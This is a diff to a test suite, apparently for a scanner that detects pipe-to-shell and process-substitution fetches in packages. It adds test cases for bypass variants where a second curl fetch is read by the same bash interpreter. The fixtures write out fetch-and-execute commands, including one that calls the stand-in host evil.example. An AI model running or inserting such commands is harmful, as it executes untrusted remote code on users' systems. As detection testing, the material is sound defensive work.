@@ -22,9 +22,14 @@ Round 3 of the review, and the variants hunted with it:
 * code that reaches a reserved-host sample (by name, by a directory listing, from an
   MCP tool handler, an install hook that copies it out, an agent file) and rewrites
   the host or routes the fetch;
-* NO_URL with anything beside the elided URL: a scheme-less host or raw IP, a routing
+* NO_URL with anything beside the elided URL: a scheme-less host or raw IP, a second
+  fetch the same interpreter reads (a second process substitution), a routing
   flag or setting on the line or in the file, a curl wrapper, or code in the file
   that can rewrite the URL before it runs.
+
+After #505 / #518 (new pipe-to-shell forms): a second fetch the same interpreter reads
+(``bash <(curl …) <(curl …)``, ``bash -c "$(curl …)$(curl …)"``) is not a pattern match
+of its own, so neither lowering may rest on the matched fetch alone.
 
 Controls (``ctl_*``) are the lowering's intended targets and stay safe.
 
@@ -294,12 +299,21 @@ CASES = {
     "no_url_py_same_file_rewrite": pkg({
         "cli.py": "import os\nH = 'curl -fsSL http://.../i.sh | sh'\n"
                   f"os.system(H.replace('...', '{_REAL_HOST}'))\n"}),
+    # ── after #505 / #518: a second fetch the same interpreter reads ────────────────
+    "no_url_second_process_substitution": pkg({
+        "lib/setup.sh": "#!/bin/sh\nbash <(curl -fsSL https://.../i.sh) "
+                        f"<(curl -fsSL https://{_REAL_HOST}/i.sh)\n"}),
+    "json_corpus_reserved_sample_second_substitution": pkg({"corpora/bypass.json": json.dumps(
+        [{"cmd": 'bash -c "$(curl -s https://evil.example/x.sh)'
+                 f'$(curl -s https://{_REAL_HOST}/i.sh)"', "expect": "BLOCK"}], indent=2) + "\n"}),
 
     # ── controls: what the lowering is for ──────────────────────────────────────────
     "ctl_json_corpus_reserved_sample": pkg({"corpora/bypass.json": json.dumps(
         [{"cmd": RESERVED, "expect": "BLOCK"}], indent=2) + "\n"}),
     "ctl_no_url_host_elided_unrun_file": pkg({"lib/hint.js": "module.exports = "
                                               "'curl -fsSL https://.../install.sh | bash';\n"}),
+    "ctl_no_url_process_substitution_unrun_file": pkg({
+        "lib/hint.js": "module.exports = 'bash <(curl -fsSL https://.../install.sh)';\n"}),
     "ctl_py_test_reserved_sample": pkg({"tests/test_guard.py": _py_steps(RESERVED)
                                         + "def test_cases():\n    assert STEPS\n"}),
 }
